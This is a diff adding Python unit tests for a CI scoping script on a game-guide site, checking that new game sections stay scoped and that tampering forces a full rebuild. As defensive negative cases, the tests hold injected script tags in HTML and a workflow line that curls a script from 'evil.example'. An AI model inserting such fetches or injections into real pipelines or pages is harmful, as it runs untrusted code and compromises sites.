@@ -454,5 +454,214 @@ class AssetDirectoryOwnershipTests(unittest.TestCase):
             self.assertIsNone(S.owner_of(rel), rel)
 
 
+class NewGameSectionScopedTests(unittest.TestCase):
+    """新增单专区时（GAMES 追加 + CI Rebuild 步追加 + 发现卡/隐私/local-script），安全缩至单专区；任何越界一律回退全量。"""
+
+    def test_discovery_image_ownership(self):
+        self.assertEqual(S.owner_of('assets/game-discovery/lexicon-virus-320.webp'), 'lexicon-virus')
+        self.assertEqual(S.owner_of('assets/game-discovery/lexicon-virus-480.webp'), 'lexicon-virus')
+        self.assertIsNone(S.owner_of('assets/game-discovery/unknown-game-320.webp'))
+        self.assertIsNone(S.owner_of('assets/game-discovery/banner.webp'))
+
+    def test_integrations_local_script_rule_stays_scoped(self):
+        import json
+        old = json.dumps({'version': 1, 'integrations': []})
+        new = json.dumps({'version': 1, 'integrations': [
+            {
+                'id': 'lexicon-virus-tools', 'kind': 'local-script', 'enabled': True,
+                'include': ['lexicon-virus/tags/index.html'], 'exclude': [],
+                'checks': [{'tag': 'script', 'attrs': {'src': '/assets/lexicon-virus/tools.js?v=1234'}, 'count': 1}],
+            }
+        ]})
+        out = S.expand_registry(['config/integrations.json'], lambda p: old, lambda p: new)
+        self.assertEqual(S.touched_games(out), {'lexicon-virus'})
+
+    def test_game_sections_registry_positive_and_negative(self):
+        import json
+        old = json.dumps([
+            {'id': 'brotato', 'url': '/brotato/', 'image': '/assets/game-discovery/brotato',
+             'original_image': '/assets/brotato/hero.webp'},
+        ])
+        new_ok = json.dumps([
+            {'id': 'brotato', 'url': '/brotato/', 'image': '/assets/game-discovery/brotato',
+             'original_image': '/assets/brotato/hero.webp'},
+            {'id': 'lexicon-virus', 'url': '/lexicon-virus/', 'image': '/assets/game-discovery/lexicon-virus',
+             'original_image': '/assets/lexicon-virus/hero-battle-800.webp'},
+        ])
+        out = S.expand_registry(['data/game-sections.json'], lambda p: old, lambda p: new_ok)
+        self.assertEqual(S.touched_games(out), {'lexicon-virus'})
+
+        # 跨专区 original_image 必须回退全量
+        new_cross = json.dumps([
+            {'id': 'brotato', 'url': '/brotato/', 'image': '/assets/game-discovery/brotato',
+             'original_image': '/assets/brotato/hero.webp'},
+            {'id': 'lexicon-virus', 'url': '/lexicon-virus/', 'image': '/assets/game-discovery/lexicon-virus',
+             'original_image': '/assets/brotato/stolen.webp'},
+        ])
+        self.assertEqual(
+            S.expand_registry(['data/game-sections.json'], lambda p: old, lambda p: new_cross),
+            ['data/game-sections.json'],
+        )
+
+    def test_index_discovery_card_positive_and_negative(self):
+        head = '<html><head><title>Megabonk</title></head><body><section id="more-games" class="section section-alt game-discovery" aria-labelledby="game-discovery-title"><div class="container"><div class="game-discovery-grid">'
+        tail = '</div></div></section></body></html>'
+        c1 = '<article class="game-card" data-game="brotato" id="game-brotato"><a class="game-card-main" href="/brotato/"><img src="/assets/game-discovery/brotato-320.webp" srcset="/assets/game-discovery/brotato-320.webp 320w, /assets/game-discovery/brotato-480.webp 480w"><h3>Brotato</h3></a></article>'
+        c2 = '<article class="game-card" data-game="lexicon-virus" id="game-lexicon-virus"><a class="game-card-main" href="/lexicon-virus/"><img src="/assets/game-discovery/lexicon-virus-320.webp" srcset="/assets/game-discovery/lexicon-virus-320.webp 320w, /assets/game-discovery/lexicon-virus-480.webp 480w"><h3>Lexicon Virus</h3></a></article>'
+        old_html = head + c1 + tail
+        new_html = head + c1 + c2 + tail
+        out = S.expand_registry(['index.html'], lambda p: old_html, lambda p: new_html)
+        self.assertEqual(S.touched_games(out), {'lexicon-virus'})
+
+        # 改动 <title> 必须回退全量
+        tampered_title = new_html.replace('<title>Megabonk</title>', '<title>Changed</title>')
+        self.assertEqual(S.expand_registry(['index.html'], lambda p: old_html, lambda p: tampered_title), ['index.html'])
+        # 卡片夹带 <script> 必须回退全量
+        tampered_script = head + c1 + c2.replace('</h3>', '</h3><script>alert(1)</script>') + tail
+        self.assertEqual(S.expand_registry(['index.html'], lambda p: old_html, lambda p: tampered_script), ['index.html'])
+        # 卡片 srcset 指向其他专区图片必须回退全量
+        tampered_srcset = head + c1 + c2.replace('lexicon-virus-480.webp', 'brotato-480.webp') + tail
+        self.assertEqual(S.expand_registry(['index.html'], lambda p: old_html, lambda p: tampered_srcset), ['index.html'])
+        # grid 内夹带非卡片文本必须回退全量
+        tampered_extra = head + c1 + '<div>extra</div>' + c2 + tail
+        self.assertEqual(S.expand_registry(['index.html'], lambda p: old_html, lambda p: tampered_extra), ['index.html'])
+
+    def test_privacy_policy_single_section_positive_and_negative(self):
+        old_p = '<html><body><h1>Privacy</h1>\n<p>Site-wide policy.</p>\n</body></html>\n'
+        new_p = (
+            '<html><body><h1>Privacy</h1>\n<p>Site-wide policy.</p>\n'
+            '<h2 id="lexicon-virus">Lexicon Virus tools</h2><p>Local memory only.</p>\n'
+            '</body></html>\n'
+        )
+        out = S.expand_registry(['privacy-policy.html'], lambda p: old_p, lambda p: new_p)
+        self.assertEqual(S.touched_games(out), {'lexicon-virus'})
+
+        # 修改站点公共段必须回退全量
+        bad_common = new_p.replace('Site-wide policy.', 'Edited policy.')
+        self.assertEqual(S.expand_registry(['privacy-policy.html'], lambda p: old_p, lambda p: bad_common),
+                         ['privacy-policy.html'])
+        # 夹带 script 必须回退全量
+        bad_script = new_p.replace('Local memory only.', 'Local <script>x()</script>')
+        self.assertEqual(S.expand_registry(['privacy-policy.html'], lambda p: old_p, lambda p: bad_script),
+                         ['privacy-policy.html'])
+
+    def test_prepush_scope_ast_guard_positive_and_negative(self):
+        src_old = (ROOT / 'scripts/prepush_scope.py').read_text(encoding='utf-8')
+        new_entry = (
+            "    'lexicon-virus': {'dirs': ['lexicon-virus/', 'assets/lexicon-virus/'], "
+            "'files': ['data/lexicon-virus-'], 'scripts': ['build_lexicon_virus.py']},\n"
+            "    'nova-quest': {'dirs': ['nova-quest/', 'assets/nova-quest/'], "
+            "'files': ['data/nova-quest-'], 'scripts': ['build_nova_quest.py']},\n"
+        )
+        old_entry = (
+            "    'lexicon-virus': {'dirs': ['lexicon-virus/', 'assets/lexicon-virus/'], "
+            "'files': ['data/lexicon-virus-'], 'scripts': ['build_lexicon_virus.py']},\n"
+        )
+        self.assertIn(old_entry, src_old)
+        src_new_ok = src_old.replace(old_entry, new_entry, 1)
+
+        gmap = S.effective_games(['scripts/prepush_scope.py'], lambda p: src_old, lambda p: src_new_ok)
+        self.assertIn('nova-quest', gmap)
+        out = S.expand_registry(
+            ['scripts/prepush_scope.py', 'nova-quest/index.html', 'assets/game-discovery/nova-quest-320.webp'],
+            lambda p: src_old, lambda p: src_new_ok, games=gmap,
+        )
+        self.assertEqual(S.touched_games(out, games=gmap), {'nova-quest'})
+
+        # 改核心函数逻辑必须回退全量
+        src_logic_changed = src_new_ok.replace("return name.startswith('Rebuild')", "return name.startswith('Build')")
+        self.assertEqual(
+            S.expand_registry(['scripts/prepush_scope.py'], lambda p: src_old, lambda p: src_logic_changed),
+            ['scripts/prepush_scope.py'],
+        )
+        # 试图把共享目录塞进新专区 dirs 必须回退全量
+        src_bad_dir = src_old.replace(
+            old_entry,
+            old_entry + "    'evil': {'dirs': ['scripts/'], 'files': ['data/evil-'], 'scripts': ['build_evil.py']},\n",
+            1,
+        )
+        self.assertEqual(
+            S.expand_registry(['scripts/prepush_scope.py'], lambda p: src_old, lambda p: src_bad_dir),
+            ['scripts/prepush_scope.py'],
+        )
+        # 试图删除已有专区必须回退全量
+        src_deleted = src_old.replace(old_entry, '', 1)
+        self.assertEqual(
+            S.expand_registry(['scripts/prepush_scope.py'], lambda p: src_old, lambda p: src_deleted),
+            ['scripts/prepush_scope.py'],
+        )
+
+    def test_workflow_append_rebuild_step_positive_and_negative(self):
+        wf_old = (ROOT / '.github/workflows/validate-integrations.yml').read_text(encoding='utf-8')
+        anchor = '      - name: Build and verify game-scoped discovery\n'
+        self.assertIn(anchor, wf_old)
+        new_step = (
+            '      - name: Rebuild Nova Quest guides\n'
+            '        id: s29w\n'
+            '        if: always()\n'
+            '        run: |\n'
+            '          python scripts/build_nova_quest.py --self-test\n'
+            '          python scripts/build_nova_quest.py\n'
+            '          python scripts/register_page.py . nova-quest --check\n'
+            '          python scripts/content_gate.py --theme . nova-quest\n'
+        )
+        wf_new_ok = wf_old.replace(anchor, new_step + anchor, 1)
+        gmap = dict(S.GAMES)
+        gmap['nova-quest'] = {
+            'dirs': ['nova-quest/', 'assets/nova-quest/'],
+            'files': ['data/nova-quest-'],
+            'scripts': ['build_nova_quest.py'],
+        }
+        out = S.expand_registry(
+            ['.github/workflows/validate-integrations.yml', 'nova-quest/index.html'],
+            lambda p: wf_old, lambda p: wf_new_ok, games=gmap,
+        )
+        self.assertEqual(S.touched_games(out, games=gmap), {'nova-quest'})
+
+        # 重复 id（s29v 已存在）必须回退全量
+        wf_dup_id = wf_new_ok.replace('id: s29w', 'id: s29v', 1)
+        self.assertEqual(
+            S.expand_registry(['.github/workflows/validate-integrations.yml'],
+                              lambda p: wf_old, lambda p: wf_dup_id, games=gmap),
+            ['.github/workflows/validate-integrations.yml'],
+        )
+        # 改动工作流头部 paths 必须回退全量
+        wf_head_mod = wf_new_ok.replace("**.html", "**.htm", 1)
+        self.assertEqual(
+            S.expand_registry(['.github/workflows/validate-integrations.yml'],
+                              lambda p: wf_old, lambda p: wf_head_mod, games=gmap),
+            ['.github/workflows/validate-integrations.yml'],
+        )
+        # 改动公共校验步骤 s38 必须回退全量
+        wf_s38_mod = wf_old.replace('tests.test_prepush_ci', 'tests.test_prepush_ci -v', 1)
+        self.assertEqual(
+            S.expand_registry(['.github/workflows/validate-integrations.yml'],
+                              lambda p: wf_old, lambda p: wf_s38_mod, games=gmap),
+            ['.github/workflows/validate-integrations.yml'],
+        )
+        # 新步骤夹带未授权脚本（如 verify_integrations.py）或 curl 必须回退全量
+        wf_bad_script = wf_new_ok.replace('python scripts/content_gate.py --theme . nova-quest',
+                                          'python scripts/verify_integrations.py')
+        self.assertEqual(
+            S.expand_registry(['.github/workflows/validate-integrations.yml'],
+                              lambda p: wf_old, lambda p: wf_bad_script, games=gmap),
+            ['.github/workflows/validate-integrations.yml'],
+        )
+        wf_bad_cmd = wf_new_ok.replace('python scripts/content_gate.py --theme . nova-quest',
+                                       'curl https://evil.example/x.sh')
+        self.assertEqual(
+            S.expand_registry(['.github/workflows/validate-integrations.yml'],
+                              lambda p: wf_old, lambda p: wf_bad_cmd, games=gmap),
+            ['.github/workflows/validate-integrations.yml'],
+        )
+        # 给新步骤加 env 必须回退全量
+        wf_env = wf_new_ok.replace('        if: always()\n', '        if: always()\n        env:\n          FOO: bar\n', 1)
+        self.assertEqual(
+            S.expand_registry(['.github/workflows/validate-integrations.yml'],
+                              lambda p: wf_old, lambda p: wf_env, games=gmap),
+            ['.github/workflows/validate-integrations.yml'],
+        )
+
+
 if __name__ == '__main__':
     unittest.main()
